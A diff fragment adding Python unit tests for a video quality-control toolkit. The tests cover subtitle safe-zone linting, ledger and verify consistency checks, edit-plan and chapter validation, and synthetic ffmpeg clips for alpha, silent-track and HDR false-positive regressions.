+                    "Dialogue: 0,0:00:00.00,0:00:02.00,B4,,0,0,0,,{\\an2\\pos(450,1000)\\bord0}Safe box\n"
+                )
+            r_b4 = run_lint_subs(bs4, profile="paid-ad-ugc", lang="en")
+            b4_codes = {f["code"] for f in r_b4["findings"]}
+            self.assertNotIn("WCAG_INLINE_CONTRAST_OVERRIDE", b4_codes)
+            self.assertEqual([f for f in r_b4["findings"] if f.get("cue") == 1], [])
+
+            vtt_ts = os.path.join(td, "vtt_ts.vtt")
+            with open(vtt_ts, "w", encoding="utf-8") as fh:
+                fh.write("WEBVTT\n\n00:00:00.000 --> 00:00:02.000 line:95%,end\nHi <00:00:00.500>there <00:00:01.000>friend.\n")
+            r_vt = run_lint_subs(vtt_ts, profile="paid-ad-ugc", lang="en")
+            vcodes = {f["code"] for f in r_vt["findings"]}
+            self.assertIn("SAFE_ZONE_BOTTOM_COLLISION", vcodes)
+            self.assertNotIn("TXT_MAX_CPL", vcodes)
+
+            # R1 + R17 + R18 + R24: ledger NEEDS_WORK/VFR decision (no deadlock!), factual 0/100 frames, probe->verify diff
+            ld = os.path.join(td, "ld_nw")
+            os.makedirs(ld)
+            with open(os.path.join(ld, "verify.json"), "w", encoding="utf-8") as fh:
+                json.dump({"status": "NEEDS_WORK", "counts": {"blocker": 0, "high": 1}}, fh)
+            with open(os.path.join(ld, "ledger.txt"), "w", encoding="utf-8") as fh:
+                fh.write(
+                    "# Remember: never write 85/100 scores\n"
+                    "MODE: audit\nPROFILE: youtube-long\nTARGET: x.mp4\nMEDIA_STOP: NO\nDECISION: BLOCKED\n"
+                    "SUMMARY: 0/100 frames dropped; missing +faststart requires remux.\n"
+                    "COVERAGE: QC | Ran verify | none\nGAP: Ears | Cannot listen | check\n"
+                    "AREA: Media Hygiene & Delivery | NEEDS_WORK | Missing faststart\n"
+                    "AREA: Sync & Timing | READY | ok\n"
+                    "AREA: Audio Mastering | READY | ok\n"
+                    "AREA: Captions & Accessibility | READY | ok\n"
+                    "FINDING: F-01 | high | Media Hygiene & Delivery | Missing faststart\n"
+                    "RECEIPT: FFPROBE | BITSTREAM_DECODE_ERROR=0, faststart=false\n"
+                    "IMPACT: Slow web start\nFIX: Remux +faststart\nVERIFY: video.py verify\n"
+                )
+            self.assertEqual(run_check(ld)["status"], "PASS", run_check(ld)["errors"])
+
+            # R18: diff(probe.json, verify.json) on identical file must not false-trigger REGRESSION
+            pr_p, vr_p = os.path.join(td, "p.json"), os.path.join(td, "v.json")
+            with open(pr_p, "w", encoding="utf-8") as fh:
+                json.dump({"files": [{"path": "/tmp/clip.mp4"}], "findings": [{"code": "AUDIO_DEAD_CHANNEL", "severity": "blocker", "file": "/tmp/clip.mp4", "detail": "dead"}]}, fh)
+            with open(vr_p, "w", encoding="utf-8") as fh:
+                json.dump({"file": "/tmp/clip.mp4", "findings": [{"code": "AUDIO_DEAD_CHANNEL", "severity": "blocker", "file": "/tmp/clip.mp4", "detail": "dead"}]}, fh)
+            self.assertEqual(run_diff(pr_p, vr_p)["status"], "OK")
+
+            # R8 + R19 + R20: ffmpeg_xfade passes BOTH plan-check and chapters; CapCut bad target_timerange doesn't crash
+            xf_p = os.path.join(td, "xf_dur.json")
+            with open(xf_p, "w", encoding="utf-8") as fh:
+                json.dump({
+                    "schema": "video_edit_plan/1.0",
+                    "sequence": {"name": "xf", "rate_num": 30, "rate_den": 1, "overlap_mode": "ffmpeg_xfade"},
+                    "assets": [{"id": "a1", "uri": "file:///tmp/a1.mov", "duration_frames": 1200}],
+                    "tracks": [{
+                        "id": "V1", "kind": "video", "role": "primary_spine",
+                        "items": [
+                            {"id": "c1", "type": "clip", "asset_id": "a1", "timeline_start_frames": 0, "duration_frames": 600, "source_in_frames": 0},
+                            {"id": "tr1", "type": "transition", "kind": "dissolve", "duration_frames": 30},
+                            {"id": "c2", "type": "clip", "asset_id": "a1", "timeline_start_frames": 600, "duration_frames": 600, "source_in_frames": 0},
+                        ],
+                    }],
+                    "markers": [
+                        {"id": "m0", "frame": 0, "kind": "chapter", "label": "Intro"},
+                        {"id": "m1", "frame": 600, "kind": "chapter", "label": "Next"},
+                        {"id": "m2", "frame": 900, "kind": "chapter", "label": "End"},
+                    ],
+                }, fh)
+            self.assertEqual(run_plan_check(xf_p)["status"], "OK", run_plan_check(xf_p)["findings"])
+            self.assertIn("00:19 Next", run_chapters(xf_p)["chapters_text"])
+
+            cc_bad = os.path.join(td, "cc_bad.json")
+            with open(cc_bad, "w", encoding="utf-8") as fh:
+                json.dump({"canvas_config": {}, "materials": {}, "tracks": [{"segments": [{"target_timerange": "bad"}]}]}, fh)
+            self.assertIn("CAPCUT_BAD_TIMERANGE", {f["code"] for f in run_plan_check(cc_bad)["findings"]})
+
+    @unittest.skipUnless(HAS_FFMPEG, "ffmpeg/ffprobe not installed")
+    def test_diff_review_r5_r6_r7_r22_live_ffmpeg_regressions(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            # R7: RGBA PNG-in-MOV alpha intermediate passes --allow-alpha --allow-no-audio as READY
+            rgba_mov = os.path.join(td, "overlay.mov")
+            _ff([
+                "-f", "lavfi", "-i", "testsrc2=s=160x90:r=30:d=1.5",
+                "-vf", "format=rgba", "-c:v", "png", "-movflags", "+faststart", rgba_mov,
+            ])
+            v_alpha = run_verify(rgba_mov, profile="motion-explainer", allow_alpha=True, allow_no_audio=True)
+            self.assertEqual(v_alpha["status"], "READY", v_alpha["findings"])
+
+            # R6: Secondary silent audio track (0:a:1) MUST block verify even when 0:a:0 is clean!
+            sec_sil = os.path.join(td, "sec_silent.mp4")
+            _ff([
+                "-f", "lavfi", "-i", "testsrc2=s=160x90:r=30:d=2",
+                "-f", "lavfi", "-i", "sine=f=440:r=48000:d=2",
+                "-f", "lavfi", "-i", "anullsrc=r=48000:cl=stereo:d=2",
+                "-filter_complex", "[1:a]pan=stereo|c0=c0|c1=c0,volume=+7dB[a0]",
+                "-map", "0:v", "-map", "[a0]", "-map", "2:a",
+                "-vf", "zscale=min=709:rin=limited:m=709:r=limited,setsar=1,setparams=color_primaries=bt709:color_trc=bt709:colorspace=bt709:range=tv,format=yuv420p",
+                "-c:v", "libx264", "-pix_fmt", "yuv420p", "-c:a", "aac", "-ar", "48000", "-movflags", "+faststart", sec_sil,
+            ])
+            v_ss = run_verify(sec_sil, profile="youtube-long")
+            self.assertEqual(v_ss["status"], "BLOCKED")
+            self.assertTrue({"AUDIO_ALL_SILENT", "AUDIO_SILENT_OR_DROPPED"} & {f["code"] for f in v_ss["findings"]})
+
+            # R5: 10-bit dark-gray HDR hold MUST NOT false-fire BLANK_WHITE_FRAME_RENDER!
+            hdr_gray = os.path.join(td, "hdr_gray.mp4")
+            _ff([
+                "-f", "lavfi", "-i", "color=c=0x464646:s=160x90:r=30:d=2.0",
+                "-f", "lavfi", "-i", "sine=f=440:r=48000:d=2.0",
+                "-vf", "format=yuv420p10le,setparams=color_primaries=bt2020:color_trc=smpte2084:colorspace=bt2020nc:range=tv",
+                "-af", "pan=stereo|c0=c0|c1=c0,volume=+7dB",
+                "-c:v", "libx264", "-pix_fmt", "yuv420p10le", "-c:a", "aac", "-ar", "48000", "-movflags", "+faststart", hdr_gray,
+            ])
+            v_hg = run_verify(hdr_gray, profile="saas-demo", allow_hdr=True)
+            self.assertNotIn("BLANK_WHITE_FRAME_RENDER", {f["code"] for f in v_hg["findings"]})
 
 
 if __name__ == "__main__":
